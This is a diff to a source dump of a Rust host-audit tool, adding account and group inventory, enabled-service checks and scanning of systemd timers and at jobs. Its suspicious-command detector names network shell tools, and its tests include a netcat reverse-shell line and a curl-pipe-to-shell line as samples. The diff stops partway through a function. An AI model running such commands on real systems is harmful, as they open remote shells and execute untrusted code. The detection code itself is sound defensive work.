@@ -3,7 +3,7 @@
 Exact dump of every source file, generated from the tree. See
 `PROJECT_NOTES.md` for capabilities and `README.md` for the quickstart.
 
-**22 files, 4250 lines total.**
+**25 files, 5282 lines total.**
 
 ## Contents
 - [`Cargo.toml`](#cargo-toml)
@@ -14,12 +14,15 @@ Exact dump of every source file, generated from the tree. See
 - [`src/checks/mod.rs`](#src-checks-mod-rs)
 - [`src/checks/system.rs`](#src-checks-system-rs)
 - [`src/checks/users.rs`](#src-checks-users-rs)
+- [`src/checks/accounts.rs`](#src-checks-accounts-rs)
 - [`src/checks/creds.rs`](#src-checks-creds-rs)
 - [`src/checks/ports.rs`](#src-checks-ports-rs)
 - [`src/checks/services.rs`](#src-checks-services-rs)
 - [`src/checks/persistence.rs`](#src-checks-persistence-rs)
+- [`src/checks/schedule.rs`](#src-checks-schedule-rs)
 - [`src/checks/integrity.rs`](#src-checks-integrity-rs)
 - [`src/checks/config.rs`](#src-checks-config-rs)
+- [`src/checks/settings.rs`](#src-checks-settings-rs)
 - [`src/checks/apps.rs`](#src-checks-apps-rs)
 - [`src/watch/mod.rs`](#src-watch-mod-rs)
 - [`src/watch/snapshot.rs`](#src-watch-snapshot-rs)
@@ -79,6 +82,17 @@ use model::{sort_findings, Finding, Report, Severity};
 use std::process::ExitCode;
 
 const VERSION: &str = env!("CARGO_PKG_VERSION");
+
+/// INFO inventories that the terminal report prints as a single entry.
+const COMPACT_TITLES: &[&str] = &[
+    "System account",
+    "Local group",
+    "Local group without members",
+    "Security setting",
+    "Enabled service",
+    "Enabled service not active",
+    "Active service not enabled",
+];
 
 fn main() -> ExitCode {
     let args: Vec<String> = std::env::args().skip(1).collect();
@@ -219,7 +233,18 @@ fn print_report(report: &Report, color: bool) {
     println!();
 
     // Findings, already sorted by severity.
-    for f in &report.findings {
+    let mut rest = report.findings.as_slice();
+    while let Some(f) = rest.first() {
+        // Long inventories (groups, enabled services...) print as one entry;
+        // the JSON report keeps one finding per item so `diff` stays precise.
+        let run = if COMPACT_TITLES.contains(&f.title.as_str()) {
+            rest.iter().take_while(|n| n.title == f.title && n.severity == f.severity).count()
+        } else {
+            1
+        };
+        let (group, tail) = rest.split_at(run);
+        rest = tail;
+
         let col = if color { f.severity.color() } else { "" };
         println!(
             "{}[{:^8}]{} {}{}{}  {}",
@@ -231,7 +256,10 @@ fn print_report(report: &Report, color: bool) {
             reset,
             dim_cat(&f.category, dim, reset),
         );
-        if !f.detail.is_empty() {
+        if run > 1 {
+            let items: Vec<&str> = group.iter().map(|g| g.detail.as_str()).collect();
+            println!("           {}: {}", run, items.join("; "));
+        } else if !f.detail.is_empty() {
             println!("           {}", f.detail);
         }
         if let Some(fix) = &f.remediation {
@@ -315,8 +343,9 @@ OPTIONS (monitor):
       --no-color/--color    Control colored output
 
 The monitor records a silent baseline on its first tick, then alerts only on
-NEW users/ports/cron/SUID/app-config, suspicious processes, port scans, SSH
-brute force, and web scanners. It never changes the system.
+NEW users/groups/ports/cron/timers/services/SUID/settings/app-config,
+suspicious processes, port scans, SSH brute force, and web scanners. It never
+changes the system.
 
 The tool only reads the system and writes its own report/log. Run as root for
 full coverage (reading /etc/shadow, other users' processes, etc.)."
@@ -847,13 +876,16 @@ mod tests {
 use crate::model::Finding;
 use crate::osdetect::Family;
 
+pub mod accounts;
 pub mod apps;
 pub mod config;
 pub mod creds;
 pub mod integrity;
 pub mod persistence;
 pub mod ports;
+pub mod schedule;
 pub mod services;
+pub mod settings;
 pub mod system;
 pub mod users;
 
@@ -870,11 +902,14 @@ pub fn run_all(ctx: &Ctx) -> Vec<Finding> {
     let mut f = Vec::new();
     system::run(ctx, &mut f);
     users::run(ctx, &mut f);
+    accounts::run(ctx, &mut f);
     ports::run(ctx, &mut f);
     services::run(ctx, &mut f);
     persistence::run(ctx, &mut f);
+    schedule::run(ctx, &mut f);
     integrity::run(ctx, &mut f);
     config::run(ctx, &mut f);
+    settings::run(ctx, &mut f);
     creds::run(ctx, &mut f);
     apps::run(ctx, &mut f);
     f
@@ -973,15 +1008,15 @@ use crate::model::{Finding, Severity};
 use crate::util;
 
 /// A parsed /etc/passwd row (fields we care about).
-struct PwEnt {
-    name: String,
-    uid: u32,
-    gid: u32,
-    home: String,
-    shell: String,
+pub(super) struct PwEnt {
+    pub(super) name: String,
+    pub(super) uid: u32,
+    pub(super) gid: u32,
+    pub(super) home: String,
+    pub(super) shell: String,
 }
 
-fn parse_passwd() -> Vec<PwEnt> {
+pub(super) fn parse_passwd() -> Vec<PwEnt> {
     let mut v = Vec::new();
     let Some(text) = util::read_file("/etc/passwd") else {
         return v;
@@ -1006,7 +1041,7 @@ fn parse_passwd() -> Vec<PwEnt> {
 }
 
 /// Shells considered "interactive login" shells.
-fn is_login_shell(shell: &str) -> bool {
+pub(super) fn is_login_shell(shell: &str) -> bool {
     let base = shell.rsplit('/').next().unwrap_or(shell);
     matches!(
         base,
@@ -1132,8 +1167,6 @@ pub fn run(ctx: &Ctx, out: &mut Vec<Finding>) {
                 );
             }
         }
-        // mark unused var to satisfy clippy without logic
-        let _ = e.gid;
     }
 }
 
@@ -1183,6 +1216,322 @@ fn check_sudoers(out: &mut Vec<Finding>) {
             "Sudoers unreadable",
             "need root to read /etc/sudoers".to_string(),
         ));
+    }
+}
+```
+
+## `src/checks/accounts.rs`
+
+```rust
+//! Local account and group inventory: one finding per account and per group,
+//! so `diff` and `monitor` show exactly which one changed. Also flags group
+//! membership that is equivalent to root.
+//!
+//! Only local files are read (`/etc/passwd`, `group`, `shadow`, `gshadow`);
+//! LDAP/SSSD users are out of scope. `users.rs` covers UID-0 clones, empty
+//! passwords, sudoers and SSH keys, so those are not repeated here.
+//!
+//! Caller: `checks::run_all` and `watch::snapshot::collect`.
+
+use super::Ctx;
+use super::users::{PwEnt, is_login_shell, parse_passwd};
+use crate::model::{Finding, Severity};
+use crate::util;
+use std::collections::HashMap;
+
+/// Members of these groups can become root (directly or in one step).
+const ROOT_EQUIVALENT: &[&str] = &[
+    "root", "sudo", "wheel", "admin", "docker", "lxd", "incus-admin", "libvirt", "disk", "shadow",
+];
+
+struct Group {
+    name: String,
+    gid: u32,
+    members: Vec<String>,
+}
+
+fn parse_group(text: &str) -> Vec<Group> {
+    text.lines()
+        .filter_map(|line| {
+            let f: Vec<&str> = line.split(':').collect();
+            if f.len() < 4 {
+                return None;
+            }
+            Some(Group {
+                name: f[0].to_string(),
+                gid: f[2].parse().ok()?,
+                members: f[3]
+                    .split(',')
+                    .map(str::trim)
+                    .filter(|m| !m.is_empty())
+                    .map(str::to_string)
+                    .collect(),
+            })
+        })
+        .collect()
+}
+
+/// A person's account, as opposed to one created for a daemon.
+fn is_human(e: &PwEnt) -> bool {
+    e.uid == 0 || (e.uid >= 1000 && e.uid != 65534)
+}
+
+/// Describe the password fields of a shadow row without revealing the hash.
+/// Including the change date makes a password reset visible to `diff`.
+fn password_state(hash: &str, last_change_days: &str) -> String {
+    match hash {
+        "" => "EMPTY".to_string(),
+        h if h.starts_with('!') || h.starts_with('*') => "locked".to_string(),
+        _ => match last_change_days.parse::<u64>() {
+            Ok(d) if d > 0 => {
+                let when = util::fmt_unix(d.saturating_mul(86_400));
+                format!("set {}", when.split(' ').next().unwrap_or(""))
+            }
+            _ => "set".to_string(),
+        },
+    }
+}
+
+fn parse_shadow(text: &str) -> HashMap<String, String> {
+    text.lines()
+        .filter_map(|line| {
+            let f: Vec<&str> = line.split(':').collect();
+            if f.len() < 3 {
+                return None;
+            }
+            Some((f[0].to_string(), password_state(f[1], f[2])))
+        })
+        .collect()
+}
+
+pub fn run(ctx: &Ctx, out: &mut Vec<Finding>) {
+    let users = parse_passwd();
+    let groups = parse_group(&util::read_file("/etc/group").unwrap_or_default());
+    let shadow = util::read_file("/etc/shadow").map(|t| parse_shadow(&t));
+
+    if users.is_empty() {
+        out.push(skipped("Local accounts unreadable", "/etc/passwd missing or empty"));
+    }
+    if groups.is_empty() {
+        out.push(skipped("Local groups unreadable", "/etc/group missing or empty"));
+    }
+
+    list_accounts(&users, &groups, shadow.as_ref(), out);
+    list_groups(&groups, out);
+    flag_groups(&users, &groups, out);
+
+    match util::read_file("/etc/gshadow") {
+        Some(text) => flag_group_passwords(&text, out),
+        // Alpine ships no gshadow, so only an unreadable one is worth noting.
+        None if !ctx.is_root && util::exists("/etc/gshadow") => {
+            out.push(skipped("Group passwords unreadable", "need root to read /etc/gshadow"))
+        }
+        None => {}
+    }
+}
+
+fn skipped(title: &str, detail: &str) -> Finding {
+    Finding::new(Severity::Skipped, "accounts", title, detail)
+}
+
+fn list_accounts(
+    users: &[PwEnt],
+    groups: &[Group],
+    shadow: Option<&HashMap<String, String>>,
+    out: &mut Vec<Finding>,
+) {
+    for e in users {
+        let password = match shadow {
+            None => "unknown (need root)",
+            Some(s) => s.get(&e.name).map(String::as_str).unwrap_or("no shadow entry"),
+        };
+        if is_human(e) {
+            let primary = groups
+                .iter()
+                .find(|g| g.gid == e.gid)
+                .map(|g| g.name.clone())
+                .unwrap_or_else(|| e.gid.to_string());
+            let mut member_of = vec![primary];
+            for g in groups.iter().filter(|g| g.members.contains(&e.name)) {
+                if !member_of.contains(&g.name) {
+                    member_of.push(g.name.clone());
+                }
+            }
+            out.push(Finding::new(
+                Severity::Info,
+                "accounts",
+                "Local user account",
+                format!(
+                    "{} uid={} groups={} shell={} home={} password={}",
+                    e.name,
+                    e.uid,
+                    member_of.join(","),
+                    e.shell,
+                    e.home,
+                    password
+                ),
+            ));
+            continue;
+        }
+        out.push(Finding::new(
+            Severity::Info,
+            "accounts",
+            "System account",
+            format!("{}({})", e.name, e.uid),
+        ));
+        // Service accounts have no reason to accept a password login.
+        if is_login_shell(&e.shell) && password.starts_with("set") {
+            out.push(
+                Finding::new(
+                    Severity::Medium,
+                    "accounts",
+                    "System account can log in with a password",
+                    format!("{} uid={} shell={}", e.name, e.uid, e.shell),
+                )
+                .with_fix(format!("If unexpected, lock it: passwd -l {}", e.name)),
+            );
+        }
+    }
+}
+
+fn list_groups(groups: &[Group], out: &mut Vec<Finding>) {
+    for g in groups {
+        let (title, detail) = if g.members.is_empty() {
+            ("Local group without members", format!("{}({})", g.name, g.gid))
+        } else {
+            ("Local group", format!("{}({}): {}", g.name, g.gid, g.members.join(",")))
+        };
+        out.push(Finding::new(Severity::Info, "accounts", title, detail));
+    }
+}
+
+fn flag_groups(users: &[PwEnt], groups: &[Group], out: &mut Vec<Finding>) {
+    for (i, g) in groups.iter().enumerate() {
+        if let Some(other) = groups[..i].iter().find(|o| o.gid == g.gid) {
+            out.push(Finding::new(
+                Severity::Medium,
+                "accounts",
+                "Duplicate GID",
+                format!("{} and {} share gid={}", g.name, other.name, g.gid),
+            ));
+        }
+
+        if g.gid != 0 && !ROOT_EQUIVALENT.contains(&g.name.as_str()) {
+            continue;
+        }
+        // Membership can come from /etc/group or from the primary GID. Stock
+        // distros give a few system accounts primary GID 0 (sync, operator),
+        // so that route only counts for human accounts.
+        let mut members = g.members.clone();
+        for e in users.iter().filter(|e| e.gid == g.gid && is_human(e)) {
+            if !members.contains(&e.name) {
+                members.push(e.name.clone());
+            }
+        }
+        for m in members.iter().filter(|m| *m != "root") {
+            // A daemon that can use sudo or docker is never normal; a person
+            // often is. Group root itself grants file access rather than a
+            // shell, and some packages (brltty) join it, so it stays MEDIUM.
+            let daemon = users.iter().any(|e| e.name == *m && !is_human(e));
+            let sev = if daemon && g.gid != 0 { Severity::High } else { Severity::Medium };
+            out.push(
+                Finding::new(
+                    sev,
+                    "accounts",
+                    "Member of root-equivalent group",
+                    format!("{} in {}", m, g.name),
+                )
+                .with_fix(format!("If unexpected, remove: gpasswd -d {} {}", m, g.name)),
+            );
+        }
+    }
+}
+
+fn flag_group_passwords(gshadow: &str, out: &mut Vec<Finding>) {
+    for line in gshadow.lines() {
+        let mut f = line.split(':');
+        let (Some(name), Some(hash)) = (f.next(), f.next()) else { continue };
+        if hash.is_empty() || hash.starts_with('!') || hash.starts_with('*') {
+            continue;
+        }
+        out.push(
+            Finding::new(
+                Severity::Medium,
+                "accounts",
+                "Group has a password",
+                format!("{} (anyone who knows it can join with newgrp)", name),
+            )
+            .with_fix(format!("Remove it: gpasswd -r {}", name)),
+        );
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn user(name: &str, uid: u32, gid: u32) -> PwEnt {
+        PwEnt {
+            name: name.to_string(),
+            uid,
+            gid,
+            home: "/".to_string(),
+            shell: "/bin/bash".to_string(),
+        }
+    }
+
+    #[test]
+    fn parses_groups_and_ignores_malformed_rows() {
+        let g = parse_group("sudo:x:27:alice,bob\nbad:x:notnum:\nshort:x\nempty:x:50:\n");
+        assert_eq!(g.len(), 2);
+        assert_eq!(g[0].members, ["alice", "bob"]);
+        assert!(g[1].members.is_empty());
+    }
+
+    #[test]
+    fn password_state_never_leaks_the_hash() {
+        assert_eq!(password_state("", "1"), "EMPTY");
+        assert_eq!(password_state("!$6$abc", "1"), "locked");
+        assert_eq!(password_state("*", ""), "locked");
+        assert_eq!(password_state("$6$abc", "19723"), "set 2024-01-01");
+        assert_eq!(password_state("$6$abc", ""), "set");
+    }
+
+    #[test]
+    fn rates_daemon_in_privileged_group_above_person() {
+        let users = [user("root", 0, 0), user("www-data", 33, 33), user("alice", 1000, 1000)];
+        let groups = parse_group("root:x:0:root\nsudo:x:27:alice,www-data\ngames:x:60:alice\n");
+        let mut out = Vec::new();
+        flag_groups(&users, &groups, &mut out);
+        let got: Vec<_> = out.iter().map(|f| (f.severity, f.detail.as_str())).collect();
+        assert_eq!(
+            got,
+            [(Severity::Medium, "alice in sudo"), (Severity::High, "www-data in sudo")]
+        );
+    }
+
+    #[test]
+    fn primary_gid_zero_counts_for_people_only() {
+        let users = [user("root", 0, 0), user("sync", 5, 0), user("eve", 1001, 0)];
+        let mut out = Vec::new();
+        flag_groups(&users, &parse_group("root:x:0:\n"), &mut out);
+        assert_eq!(out.len(), 1);
+        assert_eq!(out[0].detail, "eve in root");
+    }
+
+    #[test]
+    fn packaged_daemon_in_group_root_is_not_high() {
+        let mut out = Vec::new();
+        flag_groups(&[user("brltty", 957, 957)], &parse_group("root:x:0:brltty\n"), &mut out);
+        assert_eq!(out[0].severity, Severity::Medium);
+    }
+
+    #[test]
+    fn flags_only_usable_group_passwords() {
+        let mut out = Vec::new();
+        flag_group_passwords("a:!::\nb:*::\nc:::\nd:$6$x::\n", &mut out);
+        assert_eq!(out.len(), 1);
+        assert!(out[0].detail.starts_with("d "));
     }
 }
 ```
@@ -1622,7 +1971,7 @@ pub fn run(_ctx: &Ctx, out: &mut Vec<Finding>) {
 ## `src/checks/services.rs`
 
 ```rust
-//! Running services (systemd or OpenRC) and container runtimes.
+//! Running and enabled services (systemd or OpenRC) and container runtimes.
 //!
 //! Caller: `checks::run_all`.
 
@@ -1630,18 +1979,24 @@ use super::Ctx;
 use crate::model::{Finding, Severity};
 use crate::osdetect::Family;
 use crate::util;
+use std::collections::BTreeSet;
 use std::time::Duration;
 
 const T: Duration = Duration::from_secs(5);
 
 pub fn run(ctx: &Ctx, out: &mut Vec<Finding>) {
     match ctx.family {
-        Family::Alpine => openrc(out),
+        Family::Alpine => {
+            openrc(out);
+            enabled_openrc(out);
+        }
         _ => {
             if util::have("systemctl") {
-                systemd(out)
+                systemd(out);
+                enabled_systemd(out);
             } else if util::exists("/sbin/openrc") || util::have("rc-status") {
-                openrc(out)
+                openrc(out);
+                enabled_openrc(out);
             } else {
                 out.push(Finding::new(
                     Severity::Skipped,
@@ -1737,6 +2092,126 @@ fn openrc(out: &mut Vec<Finding>) {
     }
 }
 
+/// Unit types that can start code at boot. A socket counts: telnet, for one, is
+/// usually enabled as `telnet.socket` with no service running.
+const UNIT_TYPES: &str = "service,socket,path";
+
+/// Names of active units of the given type(s), or None if systemd can't say
+/// (for example in a container without a running systemd).
+pub(super) fn list_active_units(types: &str) -> Option<Vec<String>> {
+    let type_arg = format!("--type={}", types);
+    let o = util::run(
+        "systemctl",
+        &["list-units", &type_arg, "--state=active", "--no-legend", "--no-pager", "--plain"],
+        T,
+    )?;
+    let units = o.stdout.lines().filter_map(|l| l.split_whitespace().next());
+    o.ok.then(|| units.map(str::to_string).collect())
+}
+
+/// Split `systemctl list-unit-files` output into (enabled, disabled) names.
+fn parse_unit_files(text: &str) -> (BTreeSet<String>, BTreeSet<String>) {
+    let (mut enabled, mut disabled) = (BTreeSet::new(), BTreeSet::new());
+    for line in text.lines() {
+        let mut it = line.split_whitespace();
+        match (it.next(), it.next()) {
+            (Some(n), Some("enabled" | "enabled-runtime")) => enabled.insert(n.to_string()),
+            (Some(n), Some("disabled")) => disabled.insert(n.to_string()),
+            _ => false,
+        };
+    }
+    (enabled, disabled)
+}
+
+fn enabled_systemd(out: &mut Vec<Finding>) {
+    let type_arg = format!("--type={}", UNIT_TYPES);
+    let listing = util::run(
+        "systemctl",
+        &[
+            "list-unit-files",
+            &type_arg,
+            "--state=enabled,enabled-runtime,disabled",
+            "--no-legend",
+            "--no-pager",
+            "--plain",
+        ],
+        T,
+    );
+    let Some(listing) = listing.filter(|o| o.ok) else {
+        out.push(Finding::new(
+            Severity::Skipped,
+            "services",
+            "Enabled services unknown",
+            "systemctl list-unit-files failed",
+        ));
+        return;
+    };
+    let (enabled, disabled) = parse_unit_files(&listing.stdout);
+    let active = list_active_units(UNIT_TYPES).map(|v| v.into_iter().collect());
+    if active.is_none() {
+        out.push(Finding::new(
+            Severity::Skipped,
+            "services",
+            "Active services unknown",
+            "systemctl list-units failed; is systemd running?",
+        ));
+    }
+    report_enabled(&enabled, Some(&disabled), active.as_ref(), out);
+}
+
+fn enabled_openrc(out: &mut Vec<Finding>) {
+    let mut enabled = BTreeSet::new();
+    for level in util::list_dir("/etc/runlevels") {
+        // "shutdown" holds services started on the way down, not at boot.
+        if level != "shutdown" {
+            enabled.extend(util::list_dir(format!("/etc/runlevels/{}", level)));
+        }
+    }
+    let started: BTreeSet<String> = util::list_dir("/run/openrc/started").into_iter().collect();
+    // Nothing started means OpenRC is not running here, not that all is down.
+    let active = (!started.is_empty()).then_some(&started);
+    report_enabled(&enabled, None, active, out);
+}
+
+/// One finding per enabled unit, plus mismatches between enabled and active.
+/// `disabled` limits "active but not enabled" to units an admin could have
+/// enabled; None means every active unit qualifies.
+fn report_enabled(
+    enabled: &BTreeSet<String>,
+    disabled: Option<&BTreeSet<String>>,
+    active: Option<&BTreeSet<String>>,
+    out: &mut Vec<Finding>,
+) {
+    let short = |n: &String| n.trim_end_matches(".service").to_string();
+    let mut push = |title: &str, n: &String| {
+        out.push(Finding::new(Severity::Info, "services", title, short(n)));
+    };
+    for n in enabled {
+        push("Enabled service", n);
+    }
+    let mut not_running: Vec<String> = Vec::new();
+    match active {
+        None => not_running.extend(enabled.iter().map(short)),
+        Some(active) => {
+            // Templates such as getty@.service are never active themselves.
+            for n in enabled.iter().filter(|n| !active.contains(*n) && !n.contains("@.")) {
+                push("Enabled service not active", n);
+                not_running.push(short(n));
+            }
+            for n in active.difference(enabled) {
+                if disabled.is_none_or(|d| d.contains(n)) {
+                    push("Active service not enabled", n);
+                }
+            }
+            // Active sockets are not in the running-services list either.
+            let sockets = enabled.iter().filter(|n| active.contains(*n) && n.ends_with(".socket"));
+            not_running.extend(sockets.map(short));
+        }
+    }
+    // Running services were already checked by the caller.
+    flag_risky(&not_running, out);
+}
+
 /// Services that frequently indicate exposure or are red-team favorites.
 fn flag_risky(names: &[String], out: &mut Vec<Finding>) {
     const RISKY: &[(&str, &str)] = &[
@@ -1801,6 +2276,47 @@ fn containers(out: &mut Vec<Finding>) {
         ));
     }
 }
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn set(names: &[&str]) -> BTreeSet<String> {
+        names.iter().map(|n| n.to_string()).collect()
+    }
+
+    fn details<'a>(out: &'a [Finding], title: &str) -> Vec<&'a str> {
+        out.iter().filter(|f| f.title == title).map(|f| f.detail.as_str()).collect()
+    }
+
+    #[test]
+    fn parses_unit_file_states() {
+        let (e, d) = parse_unit_files(
+            "sshd.service enabled disabled\nx.service enabled-runtime -\nftpd.service disabled disabled\ny.service static -\n",
+        );
+        assert_eq!(e, set(&["sshd.service", "x.service"]));
+        assert_eq!(d, set(&["ftpd.service"]));
+    }
+
+    #[test]
+    fn reports_enabled_active_mismatches() {
+        let enabled = set(&["sshd.service", "nginx.service", "getty@.service", "telnet.socket"]);
+        let active = set(&["sshd.service", "ftpd.service", "dbus.service", "telnet.socket"]);
+        let mut out = Vec::new();
+        report_enabled(&enabled, Some(&set(&["ftpd.service"])), Some(&active), &mut out);
+        assert_eq!(details(&out, "Enabled service").len(), 4);
+        assert_eq!(details(&out, "Enabled service not active"), ["nginx"]);
+        assert_eq!(details(&out, "Active service not enabled"), ["ftpd"]);
+        assert!(details(&out, "Risky service enabled").contains(&"telnet.socket"));
+    }
+
+    #[test]
+    fn unknown_active_state_is_not_reported_as_down() {
+        let mut out = Vec::new();
+        report_enabled(&set(&["sshd.service"]), None, None, &mut out);
+        assert!(details(&out, "Enabled service not active").is_empty());
+    }
+}
 ```
 
 ## `src/checks/persistence.rs`
@@ -1862,9 +2378,17 @@ fn cron(out: &mut Vec<Finding>) {
         "/etc/cron.daily",
         "/etc/cron.weekly",
         "/etc/cron.monthly",
-        "/etc/periodic", // Alpine
+        "/etc/anacrontab",
+        // Alpine: /var/spool/cron/crontabs is a symlink to /etc/crontabs.
+        "/etc/crontabs",
+        "/etc/periodic/15min",
+        "/etc/periodic/hourly",
+        "/etc/periodic/daily",
+        "/etc/periodic/weekly",
+        "/etc/periodic/monthly",
         "/var/spool/cron",
         "/var/spool/cron/crontabs",
+        "/var/spool/cron/tabs", // SUSE
     ];
     for path in files {
         if !util::exists(path) {
@@ -1883,6 +2407,16 @@ fn cron(out: &mut Vec<Finding>) {
     }
 }
 
+/// True if a scheduled command pulls from the network or spawns a shell.
+pub(super) fn is_suspicious_command(command: &str) -> bool {
+    let low = command.to_lowercase();
+    // `nc` must be a whole word: "rsync " and "sync " also end in "nc ".
+    low.split(|c: char| !c.is_ascii_alphanumeric()).any(|w| w == "nc")
+        || ["curl", "wget", "ncat", "/dev/tcp", "bash -i", "base64", "python -c", "perl -e"]
+            .iter()
+            .any(|n| low.contains(n))
+}
+
 fn report_cron_file(path: &str, out: &mut Vec<Finding>) {
     let Some(text) = util::read_file(path) else {
         return;
@@ -1896,12 +2430,7 @@ fn report_cron_file(path: &str, out: &mut Vec<Finding>) {
         return;
     }
     // Louder if the job pulls from the network or spawns a shell.
-    let suspicious = active.iter().any(|l| {
-        let low = l.to_lowercase();
-        ["curl", "wget", "nc ", "ncat", "/dev/tcp", "bash -i", "base64", "python -c", "perl -e"]
-            .iter()
-            .any(|n| low.contains(n))
-    });
+    let suspicious = active.iter().any(|l| is_suspicious_command(l));
     let sev = if suspicious { Severity::High } else { Severity::Low };
     let mut f = Finding::new(
         sev,
@@ -2076,6 +2605,261 @@ fn walk_suid(dir: &str, depth: u32, out: &mut Vec<String>) {
                 out.push(p);
             }
         }
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn suspicious_command_matches_nc_as_a_word() {
+        assert!(is_suspicious_command("* * * * * root nc -e /bin/sh 10.0.0.1 4444"));
+        assert!(is_suspicious_command("/usr/bin/nc 10.0.0.1 4444"));
+        assert!(is_suspicious_command("curl http://x | sh"));
+        assert!(!is_suspicious_command("0 3 * * * root rsync -a /srv /backup"));
+        assert!(!is_suspicious_command("/bin/sync && true"));
+    }
+}
+```
+
+## `src/checks/schedule.rs`
+
+```rust
+//! Scheduled tasks other than cron: systemd timers (system and per-user) and
+//! queued `at` jobs. Cron itself is in `persistence.rs`.
+//!
+//! Timers are read from unit files, drop-ins included, so the report shows the
+//! command each one runs and works even where systemctl does not.
+//!
+//! Caller: `checks::run_all` and `watch::snapshot::collect`.
+
+use super::Ctx;
+use super::persistence::is_suspicious_command;
+use super::services::list_active_units;
+use super::users::parse_passwd;
+use crate::model::{Finding, Severity};
+use crate::util;
+use std::collections::BTreeSet;
+
+/// System unit directories, highest precedence first.
+const SYSTEM_DIRS: &[&str] = &[
+    "/etc/systemd/system",
+    "/run/systemd/system",
+    "/usr/local/lib/systemd/system",
+    "/usr/lib/systemd/system",
+    "/lib/systemd/system",
+];
+
+pub fn run(ctx: &Ctx, out: &mut Vec<Finding>) {
+    let system_dirs: Vec<String> = SYSTEM_DIRS.iter().map(|d| d.to_string()).collect();
+    let active: BTreeSet<String> = list_active_units("timer").unwrap_or_default().into_iter().collect();
+    timers(&system_dirs, &active, None, out);
+
+    // Per-user timers. Their runtime state lives in each user's own manager,
+    // so only "enabled" is known.
+    let mut homes = BTreeSet::new();
+    for e in parse_passwd() {
+        if homes.insert(e.home.clone()) {
+            let dir = format!("{}/.config/systemd/user", e.home.trim_end_matches('/'));
+            timers(&[dir], &BTreeSet::new(), Some(&e.name), out);
+        }
+    }
+    timers(&["/etc/systemd/user".to_string()], &BTreeSet::new(), Some("all users"), out);
+
+    at_jobs(out);
+
+    if !ctx.is_root {
+        out.push(Finding::new(
+            Severity::Skipped,
+            "schedule",
+            "Other users' scheduled tasks unreadable",
+            "need root to read their crontabs, at jobs and user timers",
+        ));
+    }
+}
+
+/// Report every timer in `dirs` that is enabled or currently active.
+fn timers(dirs: &[String], active: &BTreeSet<String>, owner: Option<&str>, out: &mut Vec<Finding>) {
+    let enabled = enabled_timers(dirs);
+    for name in enabled.union(active) {
+        let Some((dir, text)) = unit_text(dirs, name) else { continue };
+        let schedule = timer_schedule(&text);
+        if schedule.is_empty() {
+            continue; // masked, or not really a timer
+        }
+        let service = directive(&text, "Unit")
+            .pop()
+            .unwrap_or_else(|| name.replace(".timer", ".service"));
+        let commands = unit_text(dirs, &service).map(|(_, t)| exec_lines(&t)).unwrap_or_default();
+
+        let suspicious = commands.iter().any(|c| is_suspicious_command(c));
+        // Packages install under /usr/lib; the other places are hand-made.
+        let packaged = dir.starts_with("/usr/lib/") || dir.starts_with("/lib/");
+        let severity = if suspicious {
+            Severity::High
+        } else if packaged {
+            Severity::Info
+        } else {
+            Severity::Low
+        };
+        let state = if enabled.contains(name) { "enabled" } else { "active, not enabled" };
+        let mut f = Finding::new(
+            severity,
+            "schedule",
+            if owner.is_some() { "User systemd timer" } else { "Systemd timer" },
+            format!(
+                "{}{} ({}) {} -> {}",
+                owner.map(|o| format!("{}: ", o)).unwrap_or_default(),
+                name,
+                state,
+                schedule.join(" "),
+                if commands.is_empty() { service } else { commands.join(" ; ") }
+            ),
+        );
+        if suspicious {
+            f = f.with_fix(format!(
+                "Job fetches from network or spawns a shell; verify, then: systemctl disable --now {}",
+                name
+            ));
+        }
+        out.push(f);
+    }
+}
+
+/// Timers linked from any `*.wants` / `*.requires` directory.
+fn enabled_timers(dirs: &[String]) -> BTreeSet<String> {
+    let mut found = BTreeSet::new();
+    for dir in dirs {
+        for sub in util::list_dir(dir) {
+            if sub.ends_with(".wants") || sub.ends_with(".requires") {
+                let links = util::list_dir(format!("{}/{}", dir, sub));
+                found.extend(links.into_iter().filter(|n| n.ends_with(".timer")));
+            }
+        }
+    }
+    found
+}
+
+/// Load a unit: the first match in `dirs` plus drop-ins from all of them.
+/// `foo@bar.timer` falls back to its template `foo@.timer`.
+/// Returns the directory of the main file with the combined text.
+fn unit_text(dirs: &[String], name: &str) -> Option<(String, String)> {
+    let mut names = vec![name.to_string()];
+    if let (Some((base, _)), Some((_, ext))) = (name.split_once('@'), name.rsplit_once('.')) {
+        names.push(format!("{}@.{}", base, ext));
+    }
+    let (dir, mut text) = names.iter().find_map(|n| {
+        dirs.iter().find_map(|d| Some((d.clone(), util::read_file(format!("{}/{}", d, n))?)))
+    })?;
+    for n in &names {
+        for d in dirs {
+            let drop_in = format!("{}/{}.d", d, n);
+            let mut files = util::list_dir(&drop_in);
+            files.sort();
+            for f in files.iter().filter(|f| f.ends_with(".conf")) {
+                if let Some(t) = util::read_file(format!("{}/{}", drop_in, f)) {
+                    text.push('\n');
+                    text.push_str(&t);
+                }
+            }
+        }
+    }
+    Some((dir, text))
+}
+
+/// Values of `key=` in unit-file text. As in systemd, an empty assignment
+/// clears earlier ones, and a trailing backslash continues the line.
+fn directive(text: &str, key: &str) -> Vec<String> {
+    let mut values = Vec::new();
+    for line in text.replace("\\\n", " ").lines() {
+        let Some((k, v)) = line.trim().split_once('=') else { continue };
+        if k.trim() != key {
+            continue;
+        }
+        let v = v.split_whitespace().collect::<Vec<_>>().join(" ");
+        if v.is_empty() {
+            values.clear();
+        } else {
+            values.push(v);
+        }
+    }
+    values
+}
+
+fn timer_schedule(text: &str) -> Vec<String> {
+    ["OnCalendar", "OnBootSec", "OnStartupSec", "OnActiveSec", "OnUnitActiveSec", "OnUnitInactiveSec"]
+        .iter()
+        .flat_map(|k| directive(text, k).into_iter().map(move |v| format!("{}={}", k, v)))
+        .collect()
+}
+
+fn exec_lines(text: &str) -> Vec<String> {
+    ["ExecStartPre", "ExecStart", "ExecStartPost"]
+        .iter()
+        .flat_map(|k| directive(text, k))
+        .collect()
+}
+
+fn at_jobs(out: &mut Vec<Finding>) {
+    // Debian, RHEL, Arch/Alpine and SUSE locations respectively.
+    for dir in ["/var/spool/cron/atjobs", "/var/spool/at", "/var/spool/atd", "/var/spool/atjobs"] {
+        for name in util::list_dir(dir) {
+            // Job files are a queue letter followed by hex digits; the rest
+            // (.SEQ, spool/) is bookkeeping.
+            let is_job = name.len() > 10 && name.bytes().all(|b| b.is_ascii_alphanumeric());
+            let path = format!("{}/{}", dir, name);
+            let Some(text) = is_job.then(|| util::read_file(&path)).flatten() else { continue };
+            let command = at_command(&text);
